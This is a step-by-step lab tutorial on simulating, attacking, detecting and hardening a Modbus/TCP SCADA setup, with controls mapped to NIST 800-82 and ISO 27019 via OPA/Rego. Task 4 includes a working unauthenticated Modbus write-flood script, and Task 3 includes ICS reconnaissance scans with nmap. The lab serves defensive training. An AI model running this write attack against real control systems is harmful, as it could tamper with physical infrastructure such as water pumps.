@@ -1,0 +1,541 @@
+Simulating and Securing a SCADA Environment: Mapping Controls to NIST 800-82 and ISO 27019:2017
+Overview
+You are a junior OT security engineer at a regional water utility. The automation team has just deployed a small pump-control system based on a Modbus/TCP PLC. Before it goes into production, your task is to build a lab replica, discover how exposed it is, detect attacks against it, and then apply and prove a set of hardening controls. Finally, you must formally map each control you applied back to the relevant clauses of NIST SP 800-82 Rev 2/3 and ISO/IEC 27019:2017, and enforce that mapping as machine-checkable policy using Open Policy Agent (OPA).
+What you will build:
+• An OpenPLC runtime container acting as a Modbus/TCP PLC (the "RTU/PLC").
+• A pymodbus master/HMI simulator and attack script (the "engineering workstation / adversary").
+• A Conpot ICS honeypot representing a decoy/monitoring sensor.
+• A monitoring pipeline using tshark to detect Modbus write floods.
+• A control inventory in JSON, validated against NIST 800-82 / ISO 27019 mappings with OPA/Rego.
+Estimated time: 2.5-3 hours.
+Learning Objectives
+By the end of this lab you will be able to:
+1. Stand up a realistic Modbus/TCP SCADA environment entirely in Docker.
+2. Enumerate ICS protocols and devices with nmap NSE and pymodbus.
+3. Demonstrate an unauthenticated Modbus write attack and explain why it works.
+4. Capture and analyse ICS traffic with tshark to build a simple detection.
+5. Apply network segmentation, read-only access and host hardening controls.
+6. Map each technical control to specific NIST SP 800-82 and ISO/IEC 27019:2017 controls.
+7. Encode that mapping as OPA/Rego policy and automatically verify compliance.
+Prerequisites
+• Comfort with the Linux shell, apt, Docker basics and a text editor-free (heredoc) workflow.
+• Conceptual understanding of Modbus/TCP (function codes, coils, registers), the Purdue model, and the purpose of NIST 800-82 and ISO 27019.
+• The provided Ubuntu 22.04 server with a non-root sudo user and internet access.
+Lab Environment Setup
+1. Update the system and install base tooling
+sudo apt-get update
+sudo apt-get install -y --no-install-recommends \
+  git curl ca-certificates jq nmap tshark tcpdump \
+  python3 python3-venv python3-pip unzip
+When the tshark configuration dialog asks whether non-root users should capture packets, choose Yes:
+sudo dpkg-reconfigure -f noninteractive wireshark-common
+sudo usermod -aG wireshark "$USER"
+Expected output (key line):
+Adding user `<you>' to group `wireshark' ...
+	The group change applies to NEW shells. To use it immediately in your current shell:
+newgrp wireshark
+2. Install Docker Engine
+curl -fsSL https://get.docker.com | sudo sh
+sudo usermod -aG docker "$USER"
+newgrp docker
+docker version --format '{{.Server.Version}}'
+Expected output (a version string, yours may differ):
+27.5.1
+3. Create the lab workspace and a dedicated Docker network
+mkdir -p ~/scada-lab/{compose,hmi,attack,detect,policy,inventory,pcaps}
+cd ~/scada-lab
+docker network create --subnet 172.30.0.0/24 ot_lan
+Expected output:
+<network id hash>
+4. Create a Python virtual environment for the HMI/attacker tools
+python3 -m venv ~/scada-lab/venv
+source ~/scada-lab/venv/bin/activate
+pip install --upgrade pip
+pip install "pymodbus==3.6.9"
+python -c "import pymodbus; print('pymodbus', pymodbus.__version__)"
+Expected output:
+pymodbus 3.6.9
+Leave this venv activated for the HMI/attack tasks (re-run source ~/scada-lab/venv/bin/activate in new shells).
+Task 1: Deploy the OpenPLC PLC and a pymodbus HMI
+In this task you deploy the PLC (OpenPLC runtime) and verify Modbus/TCP connectivity from an HMI client.
+Step 1.1 - Start the OpenPLC runtime container
+docker run -d --name plc \
+  --network ot_lan --ip 172.30.0.10 \
+  -p 502:502 -p 8080:8080 \
+  openplc/openplc:v3
+Expected output:
+<container id hash>
+	Pull may take a minute. If openplc/openplc:v3 is unavailable, substitute the untagged openplc/openplc and record the digest you used.
+Step 1.2 - Confirm the PLC is listening on Modbus port 502
+sleep 20
+docker exec plc sh -c "command -v ss >/dev/null && ss -lntp | grep 502 || netstat -lntp | grep 502"
+Expected output (something containing):
+LISTEN 0 ... 0.0.0.0:502 ...
+The OpenPLC runtime exposes a management web server on 8080 and starts a Modbus/TCP slave on 502. By default it runs with no loaded program; the Modbus master server is active once the runtime starts.
+Step 1.3 - Build a minimal HMI poller with pymodbus
+cat <<'EOF' > ~/scada-lab/hmi/hmi_poll.py
+#!/usr/bin/env python3
+"""Minimal HMI: read 8 coils and 8 holding registers from the PLC."""
+import sys
+from pymodbus.client import ModbusTcpClient
+HOST = sys.argv[1] if len(sys.argv) > 1 else "127.0.0.1"
+PORT = int(sys.argv[2]) if len(sys.argv) > 2 else 502
+client = ModbusTcpClient(HOST, port=PORT, timeout=3)
+if not client.connect():
+    print(f"CONNECT FAIL to {HOST}:{PORT}")
+    sys.exit(1)
+coils = client.read_coils(0, 8, slave=1)
+regs = client.read_holding_registers(0, 8, slave=1)
+if coils.isError():
+    print("coils: ERROR", coils)
+else:
+    print("coils[0-7]  :", coils.bits[:8])
+if regs.isError():
+    print("regs : ERROR", regs)
+else:
+    print("holdreg[0-7]:", regs.registers)
+client.close()
+EOF
+chmod +x ~/scada-lab/hmi/hmi_poll.py
+Step 1.4 - Poll the PLC
+source ~/scada-lab/venv/bin/activate
+python ~/scada-lab/hmi/hmi_poll.py 127.0.0.1 502
+Expected output (values may be all False/0 since no program is loaded):
+coils[0-7]  : [False, False, False, False, False, False, False, False]
+holdreg[0-7]: [0, 0, 0, 0, 0, 0, 0, 0]
+If you see coils: ERROR with an exception response, the slave address differs; that is addressed in Troubleshooting.
+Verification
+docker ps --filter name=plc --format '{{.Names}} {{.Status}}'
+python ~/scada-lab/hmi/hmi_poll.py 127.0.0.1 502 | grep -E "coils|holdreg"
+Pass criteria: the container shows Up, and the poller prints both coils[0-7] and holdreg[0-7] lines without CONNECT FAIL.
+Task 2: Deploy the Conpot ICS honeypot
+A honeypot gives you a second, intentionally-exposed device so detection and scanning produce interesting results. Conpot emulates Modbus and S7comm services.
+Step 2.1 - Run Conpot on the OT network
+docker run -d --name conpot \
+  --network ot_lan --ip 172.30.0.20 \
+  honeynet/conpot:latest \
+  conpot --template default
+Expected output:
+<container id hash>
+Step 2.2 - Confirm Conpot emulates Modbus
+sleep 10
+docker logs conpot 2>&1 | grep -iE "modbus|listening|server" | head
+Expected output (key lines, wording may vary):
+... Modbus server started on: ('0.0.0.0', 502)
+... Serving on ('0.0.0.0', 502)
+Step 2.3 - Poll the honeypot from the HMI
+Reach Conpot by its OT-network IP from inside a throwaway container (your host is not on ot_lan):
+docker run --rm --network ot_lan python:3.11-slim sh -c \
+  "pip install -q pymodbus==3.6.9 && python - 172.30.0.20 502" <<'PY'
+import sys
+from pymodbus.client import ModbusTcpClient
+c = ModbusTcpClient(sys.argv[1], port=int(sys.argv[2]), timeout=3)
+print("connected:", c.connect())
+r = c.read_holding_registers(0, 4, slave=1)
+print("regs:", getattr(r, "registers", r))
+c.close()
+PY
+Expected output (values from the Conpot template; may differ):
+connected: True
+regs: [0, 0, 0, 0]
+Verification
+docker ps --filter name=conpot --format '{{.Names}} {{.Status}}'
+docker logs conpot 2>&1 | grep -ci modbus
+Pass criteria: Conpot is Up, and the Modbus log count is >= 1.
+Task 3: Enumerate the SCADA network with nmap NSE
+As an attacker or auditor, you first map ICS devices. You will run nmap from inside the OT network.
+Step 3.1 - Scan both devices for Modbus/S7 from an in-network container
+docker run --rm --network ot_lan instrumentisto/nmap:latest \
+  -sV -p 502,8080,102 \
+  --script modbus-discover,s7-info \
+  172.30.0.10 172.30.0.20
+Expected output (abridged - the Modbus script should report on at least one host):
+Nmap scan report for 172.30.0.10
+PORT     STATE  SERVICE
+502/tcp  open   mbap
+| modbus-discover:
+|   sid 0x1:
+|     ...
+8080/tcp open   http-proxy
+...
+Nmap scan report for 172.30.0.20
+PORT    STATE SERVICE
+502/tcp open  mbap
+| modbus-discover:
+...
+	The modbus-discover script probes slave IDs and may report device identification from Conpot (which advertises vendor strings). OpenPLC may only confirm the port is open. Either result is valid evidence of an exposed Modbus endpoint.
+Step 3.2 - Record the findings into the inventory
+cat <<'EOF' > ~/scada-lab/inventory/discovered.json
+{
+  "scan_date": "LAB",
+  "assets": [
+    {"ip": "172.30.0.10", "role": "PLC", "software": "OpenPLC", "modbus_tcp_open": true, "auth_required": false},
+    {"ip": "172.30.0.20", "role": "honeypot", "software": "Conpot", "modbus_tcp_open": true, "auth_required": false}
+  ]
+}
+EOF
+jq . ~/scada-lab/inventory/discovered.json
+Expected output: the JSON pretty-printed with two assets.
+Verification
+jq '.assets | length' ~/scada-lab/inventory/discovered.json
+jq '[.assets[] | select(.modbus_tcp_open==true)] | length' ~/scada-lab/inventory/discovered.json
+Pass criteria: both commands return 2.
+Task 4: Demonstrate an unauthenticated Modbus write attack
+Modbus/TCP has no authentication or integrity protection. You will prove this by writing coils and registers you do not own.
+Step 4.1 - Build the attack script
+cat <<'EOF' > ~/scada-lab/attack/modbus_write.py
+#!/usr/bin/env python3
+"""Adversary: force coils and overwrite holding registers on a Modbus slave."""
+import sys, time
+from pymodbus.client import ModbusTcpClient
+HOST = sys.argv[1] if len(sys.argv) > 1 else "127.0.0.1"
+PORT = int(sys.argv[2]) if len(sys.argv) > 2 else 502
+COUNT = int(sys.argv[3]) if len(sys.argv) > 3 else 50   # write flood size
+c = ModbusTcpClient(HOST, port=PORT, timeout=3)
+if not c.connect():
+    print("CONNECT FAIL"); sys.exit(1)
+ok = 0
+for i in range(COUNT):
+    r1 = c.write_coil(0, True, slave=1)         # FC5  force single coil ON
+    r2 = c.write_register(0, 1337, slave=1)     # FC6  preset single register
+    if not r1.isError() and not r2.isError():
+        ok += 1
+    time.sleep(0.02)
+print(f"writes_attempted={COUNT} writes_ok={ok}")
+c.close()
+EOF
+chmod +x ~/scada-lab/attack/modbus_write.py
+Step 4.2 - Attack the PLC
+source ~/scada-lab/venv/bin/activate
+python ~/scada-lab/attack/modbus_write.py 127.0.0.1 502 50
+Expected output (the key point is that writes succeed without any credentials):
+writes_attempted=50 writes_ok=50
+	If writes_ok=0 while connect succeeds, the slave rejected the function code; this is expected on some OpenPLC builds that disallow writes without a loaded program. In that case run the same attack against Conpot (Step 4.3) which accepts writes, and note the difference as a finding.
+Step 4.3 - Confirm effect / attack the honeypot
+docker run --rm --network ot_lan -v ~/scada-lab/attack:/a python:3.11-slim \
+  sh -c "pip install -q pymodbus==3.6.9 && python /a/modbus_write.py 172.30.0.20 502 50"
+Expected output:
+writes_attempted=50 writes_ok=50
+Verification
+# Re-poll the PLC: coil0 and holding register 0 should reflect the attacker's values
+python ~/scada-lab/hmi/hmi_poll.py 127.0.0.1 502
+Pass criteria: at least one of the attacks reports writes_ok > 0, demonstrating unauthenticated write capability. Record which target accepted writes.
+Task 5: Capture and detect the attack with tshark
+A detection control: identify Modbus write-function floods on the wire.
+Step 5.1 - Start a capture on the PLC port mapping
+Run a 30-second capture on the host loopback where port 502 is published:
+cd ~/scada-lab/pcaps
+timeout 30 tshark -i lo -f "tcp port 502" -w attack.pcap &
+CAP_PID=$!
+sleep 2
+# Generate traffic to be captured
+source ~/scada-lab/venv/bin/activate
+python ~/scada-lab/hmi/hmi_poll.py 127.0.0.1 502 >/dev/null
+python ~/scada-lab/attack/modbus_write.py 127.0.0.1 502 60 >/dev/null
+wait $CAP_PID
+ls -lh attack.pcap
+Expected output:
+-rw------- 1 <you> <you>  ... attack.pcap
+	If tshark reports a permissions error on lo, your wireshark group membership has not taken effect. Open a fresh shell or run newgrp wireshark, then retry.
+Step 5.2 - Count Modbus write-function packets
+Modbus write function codes are 5 (write single coil), 6 (write single register), 15, 16. Filter on them:
+tshark -r attack.pcap -Y "mbtcp && modbus.func_code in {5 6 15 16}" 2>/dev/null \
+  | wc -l
+Expected output (should be large - roughly 2 per attack iteration):
+120
+Step 5.3 - Build a reusable detection script
+Specification: write a Bash script detect/detect_writes.sh that takes a pcap path and a threshold, counts Modbus write-function packets, and prints ALERT if the count exceeds the threshold, otherwise OK. It must exit 1 on alert, 0 otherwise.
+Starter with TODOs:
+cat <<'EOF' > ~/scada-lab/detect/detect_writes.sh
+#!/usr/bin/env bash
+set -euo pipefail
+PCAP="${1:?usage: detect_writes.sh <pcap> <threshold>}"
+THRESHOLD="${2:?usage: detect_writes.sh <pcap> <threshold>}"
+# TODO 1: count packets whose modbus.func_code is 5,6,15 or 16 in $PCAP
+#         store the integer in COUNT
+COUNT=0   # <-- replace
+# TODO 2: if COUNT > THRESHOLD print "ALERT ... COUNT=$COUNT" and exit 1
+#         else print "OK ... COUNT=$COUNT" and exit 0
+EOF
+chmod +x ~/scada-lab/detect/detect_writes.sh
+Complete it, then test:
+bash ~/scada-lab/detect/detect_writes.sh ~/scada-lab/pcaps/attack.pcap 30; echo "exit=$?"
+Expected result when your solution is correct (count is well above 30):
+ALERT modbus write flood COUNT=120
+exit=1
+Reference solution (compare after attempting):
+cat <<'EOF' > ~/scada-lab/detect/detect_writes.sh
+#!/usr/bin/env bash
+set -euo pipefail
+PCAP="${1:?usage: detect_writes.sh <pcap> <threshold>}"
+THRESHOLD="${2:?usage: detect_writes.sh <pcap> <threshold>}"
+COUNT=$(tshark -r "$PCAP" -Y "mbtcp && modbus.func_code in {5 6 15 16}" 2>/dev/null | wc -l)
+if [ "$COUNT" -gt "$THRESHOLD" ]; then
+  echo "ALERT modbus write flood COUNT=$COUNT"; exit 1
+else
+  echo "OK modbus write COUNT=$COUNT"; exit 0
+fi
+EOF
+chmod +x ~/scada-lab/detect/detect_writes.sh
+Verification
+bash ~/scada-lab/detect/detect_writes.sh ~/scada-lab/pcaps/attack.pcap 30; echo "exit=$?"
+Pass criteria: prints ALERT ... and exit=1.
+Task 6: Apply hardening controls
+You will apply three concrete controls that map to NIST 800-82 / ISO 27019: network segmentation (restrict who can reach 502), least-privilege (read-only HMI path), and host exposure reduction (stop publishing 502 to the host).
+Step 6.1 - Stop exposing the PLC Modbus port on the host (reduce attack surface)
+Remove the -p 502:502 publication; keep the PLC reachable only on the internal OT network.
+docker rm -f plc
+docker run -d --name plc \
+  --network ot_lan --ip 172.30.0.10 \
+  -p 127.0.0.1:8080:8080 \
+  openplc/openplc:v3
+sleep 15
+Expected output: a new container id, then no further output.
+Step 6.2 - Prove the host can no longer reach Modbus directly
+timeout 5 python ~/scada-lab/hmi/hmi_poll.py 127.0.0.1 502 || echo "DENIED-FROM-HOST"
+Expected output:
+CONNECT FAIL to 127.0.0.1:502
+DENIED-FROM-HOST
+(The management port 8080 is now bound only to loopback, and 502 is not published at all.)
+Step 6.3 - Create a segmented "HMI zone" and allow only the HMI host
+Create a second network to represent the supervisory zone and attach a dedicated HMI container. Only containers you explicitly attach to ot_lan can reach the PLC.
+docker network create --subnet 172.31.0.0/24 hmi_zone
+# Authorised HMI: attached to BOTH zones (a controlled conduit)
+docker run -d --name hmi \
+  --network hmi_zone \
+  python:3.11-slim sleep infinity
+docker network connect ot_lan hmi
+docker exec hmi sh -c "pip install -q pymodbus==3.6.9"
+Expected output: container ids; pip install completes silently.
+Step 6.4 - Verify authorised vs unauthorised access
+Authorised HMI (on ot_lan) can reach the PLC:
+docker exec hmi python - 172.30.0.10 502 <<'PY'
+import sys
+from pymodbus.client import ModbusTcpClient
+c = ModbusTcpClient(sys.argv[1], port=int(sys.argv[2]), timeout=3)
+print("AUTHORISED connect:", c.connect())
+c.close()
+PY
+Expected output:
+AUTHORISED connect: True
+An unauthorised host (only on hmi_zone, not ot_lan) cannot:
+docker run --rm --network hmi_zone python:3.11-slim sh -c \
+  "pip install -q pymodbus==3.6.9 && python - 172.30.0.10 502" <<'PY'
+import sys
+from pymodbus.client import ModbusTcpClient
+c = ModbusTcpClient(sys.argv[1], port=int(sys.argv[2]), timeout=4)
+print("UNAUTH connect:", c.connect())
+c.close()
+PY
+Expected output (the two subnets are not routed to each other by Docker):
+UNAUTH connect: False
+Step 6.5 - Record applied controls in the inventory
+cat <<'EOF' > ~/scada-lab/inventory/controls.json
+{
+  "controls": [
+    {
+      "id": "C-SEG-01",
+      "name": "Network segmentation / zones and conduits",
+      "implemented": true,
+      "nist_800_82": "SC-7 (Boundary Protection)",
+      "iso_27019": "13.1.3 (Segregation in networks)"
+    },
+    {
+      "id": "C-EXP-01",
+      "name": "Reduce host attack surface (no public Modbus port)",
+      "implemented": true,
+      "nist_800_82": "CM-7 (Least Functionality)",
+      "iso_27019": "13.1.1 (Network controls)"
+    },
+    {
+      "id": "C-ACC-01",
+      "name": "Least-privilege supervisory access via controlled conduit",
+      "implemented": true,
+      "nist_800_82": "AC-3 (Access Enforcement)",
+      "iso_27019": "9.1.2 (Access to networks and network services)"
+    },
+    {
+      "id": "C-MON-01",
+      "name": "Protocol-aware monitoring / anomaly detection",
+      "implemented": true,
+      "nist_800_82": "SI-4 (System Monitoring)",
+      "iso_27019": "12.4.1 (Event logging)"
+    }
+  ]
+}
+EOF
+jq '.controls | length' ~/scada-lab/inventory/controls.json
+Expected output:
+4
+Verification
+docker exec hmi python -c "from pymodbus.client import ModbusTcpClient as C; c=C('172.30.0.10',port=502,timeout=3); print('hmi_reach', c.connect()); c.close()"
+timeout 5 python ~/scada-lab/hmi/hmi_poll.py 127.0.0.1 502 || echo "host_denied"
+Pass criteria: hmi_reach True and host_denied (host cannot reach 502), proving segmentation and surface reduction both work.
+Task 7: Enforce the control-to-standard mapping with OPA/Rego
+Auditors require that every claimed control carries a valid NIST 800-82 and ISO 27019 reference, and that mandatory controls are actually implemented. You will encode this as policy and run it in CI style.
+Step 7.1 - Install OPA
+cd ~/scada-lab/policy
+curl -L -o opa https://openpolicyagent.org/downloads/v0.68.0/opa_linux_amd64_static
+chmod +x opa
+./opa version
+Expected output (key line):
+Version: 0.68.0
+Step 7.2 - Write the Rego policy
+Specification: the policy must raise a deny message if any of these are true:
+• a control is missing a nist_800_82 field,
+• a control is missing an iso_27019 field,
+• a control in the required set (C-SEG-01, C-ACC-01, C-MON-01) is not implemented.
+Starter with TODOs:
+cat <<'EOF' > ~/scada-lab/policy/scada.rego
+package scada
+required := {"C-SEG-01", "C-ACC-01", "C-MON-01"}
+# TODO 1: deny when a control lacks a non-empty nist_800_82 mapping
+deny contains msg if {
+    some c in input.controls
+    # <-- add condition
+    msg := sprintf("control %s missing NIST 800-82 mapping", [c.id])
+}
+# TODO 2: deny when a control lacks a non-empty iso_27019 mapping
+# (write a second deny rule)
+# TODO 3: deny when a required control is not implemented
+# (write a third deny rule; use the 'required' set)
+EOF
+Complete the three rules, then run the policy against your inventory:
+./opa eval -i ~/scada-lab/inventory/controls.json -d scada.rego \
+  'data.scada.deny' --format pretty
+Expected result with a correctly completed policy and a complete inventory:
+[]
+An empty deny set means the inventory is compliant.
+Step 7.3 - Prove the policy catches a violation
+Temporarily break the inventory and re-run:
+jq 'del(.controls[0].nist_800_82)' ~/scada-lab/inventory/controls.json > /tmp/bad.json
+./opa eval -i /tmp/bad.json -d scada.rego 'data.scada.deny' --format pretty
+Expected output:
+[
+  "control C-SEG-01 missing NIST 800-82 mapping"
+]
+Reference solution (compare after attempting):
+cat <<'EOF' > ~/scada-lab/policy/scada.rego
+package scada
+required := {"C-SEG-01", "C-ACC-01", "C-MON-01"}
+deny contains msg if {
+    some c in input.controls
+    not c.nist_800_82
+    msg := sprintf("control %s missing NIST 800-82 mapping", [c.id])
+}
+deny contains msg if {
+    some c in input.controls
+    c.nist_800_82 == ""
+    msg := sprintf("control %s missing NIST 800-82 mapping", [c.id])
+}
+deny contains msg if {
+    some c in input.controls
+    not c.iso_27019
+    msg := sprintf("control %s missing ISO 27019 mapping", [c.id])
+}
+deny contains msg if {
+    some c in input.controls
+    c.iso_27019 == ""
+    msg := sprintf("control %s missing ISO 27019 mapping", [c.id])
+}
+deny contains msg if {
+    some id in required
+    not implemented_ids[id]
+    msg := sprintf("required control %s is not implemented", [id])
+}
+implemented_ids contains c.id if {
+    some c in input.controls
+    c.implemented == true
+}
+EOF
+Verification
+# Clean inventory must pass (empty deny)
+./opa eval -i ~/scada-lab/inventory/controls.json -d ~/scada-lab/policy/scada.rego \
+  'data.scada.deny' --format raw
+# Broken inventory must fail (non-empty)
+./opa eval -i /tmp/bad.json -d ~/scada-lab/policy/scada.rego \
+  'data.scada.deny' --format raw
+Expected output:
+[]
+["control C-SEG-01 missing NIST 800-82 mapping"]
+Pass criteria: clean inventory yields []; broken inventory yields a non-empty list.
+Troubleshooting
+Symptom	Likely cause	Fix
+hmi_poll.py prints CONNECT FAIL in Task 1	PLC container not fully started	docker logs plc; wait 20-30s; confirm 502 is listening inside the container
+Poller prints coils: ERROR ... IllegalAddress/IllegalFunction	OpenPLC has no program loaded or uses a different slave id	Try slave=0 or slave=255 in the script; or just confirm the TCP connect succeeds as evidence of exposure
+writes_ok=0 against the PLC in Task 4	OpenPLC build rejects writes with no program loaded	Run the attack against Conpot (172.30.0.20) which accepts writes; document the difference
+tshark: permission denied capturing on lo	wireshark group not active in this shell	newgrp wireshark or open a new SSH session, then retry
+tshark shows 0 Modbus packets	Capture window ended before traffic, or filter typo	Ensure the capture starts first (sleep 2), traffic runs during the window; verify mbtcp with tshark -r attack.pcap -c 5
+Conpot container exits immediately	Image/template mismatch	docker logs conpot; retry with just honeynet/conpot:latest conpot (default template)
+docker: permission denied on socket	docker group not active	newgrp docker or re-login
+OPA deny non-empty on clean inventory	A TODO rule is too broad (e.g. matches implemented==true wrongly)	Re-check each rule against the reference solution; test with --format pretty to read messages
+UNAUTH connect: True in Step 6.4	You attached the unauthorised container to ot_lan by mistake	docker inspect <ctr> --format '{{json .NetworkSettings.Networks}}'; ensure only hmi_zone is attached
+Challenge Extension
+Add an integrity/allow-list detection for Modbus. Extend detect_writes.sh (or a new Python script using pyshark/tshark JSON output) so that it does not merely count writes, but flags any write to a register/coil address outside an approved list (for example, writes to register 0 are approved; writes to any other address are an alert). Then add a new control C-INT-01 to controls.json mapped to NIST SI-10 (Information Input Validation) and ISO 12.2.1, and confirm your OPA policy still returns []. Deliverable: a command that produces ALERT unauthorised register write addr=<n> when the attacker targets an unapproved address.
+Validation Checklist
+Run this script; it checks every task. All lines must print PASS.
+cat <<'EOF' > ~/scada-lab/validate.sh
+#!/usr/bin/env bash
+set -uo pipefail
+P(){ echo "PASS - $1"; }
+F(){ echo "FAIL - $1"; FAILED=1; }
+FAILED=0
+cd ~/scada-lab
+# Task 1: PLC up
+docker ps --filter name=plc --format '{{.Status}}' | grep -q Up && P "T1 PLC running" || F "T1 PLC running"
+# Task 2: Conpot up and emulating modbus
+docker ps --filter name=conpot --format '{{.Status}}' | grep -q Up && P "T2 Conpot running" || F "T2 Conpot running"
+[ "$(docker logs conpot 2>&1 | grep -ci modbus)" -ge 1 ] && P "T2 Conpot modbus" || F "T2 Conpot modbus"
+# Task 3: inventory has 2 modbus-open assets
+[ "$(jq '[.assets[]|select(.modbus_tcp_open==true)]|length' inventory/discovered.json)" = "2" ] \
+  && P "T3 discovery inventory" || F "T3 discovery inventory"
+# Task 5: detection script alerts on the captured attack
+if [ -f pcaps/attack.pcap ]; then
+  bash detect/detect_writes.sh pcaps/attack.pcap 30 >/dev/null 2>&1 || true
+  bash detect/detect_writes.sh pcaps/attack.pcap 30 2>/dev/null | grep -q ALERT \
+    && P "T5 detection alerts" || F "T5 detection alerts"
+else
+  F "T5 pcap missing"
+fi
+# Task 6: segmentation - authorised reaches, host does not
+docker exec hmi python -c "from pymodbus.client import ModbusTcpClient as C;c=C('172.30.0.10',port=502,timeout=3);print(c.connect());c.close()" 2>/dev/null \
+  | grep -q True && P "T6 authorised HMI reaches PLC" || F "T6 authorised HMI reaches PLC"
+if timeout 5 python venv/bin/python hmi/hmi_poll.py 127.0.0.1 502 2>/dev/null | grep -q coils; then
+  F "T6 host still reaches 502"
+else
+  P "T6 host cannot reach 502"
+fi
+# Task 7: OPA clean passes, broken fails
+if [ -x policy/opa ]; then
+  CLEAN=$(policy/opa eval -i inventory/controls.json -d policy/scada.rego 'data.scada.deny' --format raw 2>/dev/null)
+  [ "$CLEAN" = "[]" ] && P "T7 OPA clean inventory compliant" || F "T7 OPA clean inventory compliant"
+  jq 'del(.controls[0].nist_800_82)' inventory/controls.json > /tmp/bad.json
+  BAD=$(policy/opa eval -i /tmp/bad.json -d policy/scada.rego 'data.scada.deny' --format raw 2>/dev/null)
+  [ "$BAD" != "[]" ] && P "T7 OPA catches violation" || F "T7 OPA catches violation"
+else
+  F "T7 opa binary missing"
+fi
+echo "-----"
+[ "$FAILED" = "0" ] && echo "ALL CHECKS PASSED" || echo "SOME CHECKS FAILED"
+EOF
+chmod +x ~/scada-lab/validate.sh
+bash ~/scada-lab/validate.sh
+Expected final line:
+ALL CHECKS PASSED
+	Note: the hmi_poll.py host check uses venv/bin/python directly so it works without re-activating the venv.
+Cleanup
+docker rm -f plc conpot hmi 2>/dev/null
+docker network rm ot_lan hmi_zone 2>/dev/null
+deactivate 2>/dev/null || true
+# Optional: remove all lab files and images
+# rm -rf ~/scada-lab
+# docker rmi openplc/openplc:v3 honeynet/conpot:latest instrumentisto/nmap:latest python:3.11-slim
+Expected output: the three containers and two networks are removed (names echoed).
+Summary and Key Takeaways
+• Modbus/TCP is inherently insecure: you proved unauthenticated reads and writes against a live PLC/honeypot. Security must come from the surrounding architecture, not the protocol.
+• Defence relies on zones and conduits: by removing the published host port and splitting ot_lan from hmi_zone, you demonstrated boundary protection and least-functionality in a way an unauthorised host cannot bypass.
+• Detection is protocol-aware: a simple tshark filter on write function codes (5/6/15/16) turns raw captures into an actionable alert, aligning with continuous monitoring expectations.
+• Controls must be traceable: you mapped each technical measure to concrete NIST SP 800-82 controls (SC-7, CM-7, AC-3, SI-4) and ISO/IEC 27019:2017 clauses (13.1.3, 13.1.1, 9.1.2, 12.4.1), then made that mapping machine-enforceable with OPA/Rego - so an auditor (or a CI pipeline) can verify compliance automatically.
+• The same workflow - simulate, attack, detect, harden, map, verify - scales directly to real ICS/SCADA assessments where you cannot experiment on production equipment.
+
+ 
